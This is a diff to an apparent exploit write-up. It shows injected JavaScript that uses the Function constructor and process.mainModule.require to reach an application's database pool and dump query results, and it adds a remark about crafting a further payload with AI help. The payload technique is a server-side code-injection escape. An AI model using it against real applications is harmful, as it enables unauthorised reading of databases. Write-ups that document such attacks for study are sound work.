@@ -210,11 +210,13 @@ await promise.catch(async (e) => {
   const getPool = new Function("return process.mainModule.require('/app/src/db.js')")
  
   const pool = getPool()
-  const result = await pool.query("SELECT tablename FROM pg_tables WHERE schemaname = 'public'")
+  const result = await pool.query("DB QUERY")
  
   log(JSON.stringify(result.rows)) // make output a little nicer
 })
 ```
 
-Now using what i know of the connection string the database and the 
+Now using what i know of the connection string and the database pools i can craft a new payload with the help of AI
+
+
 
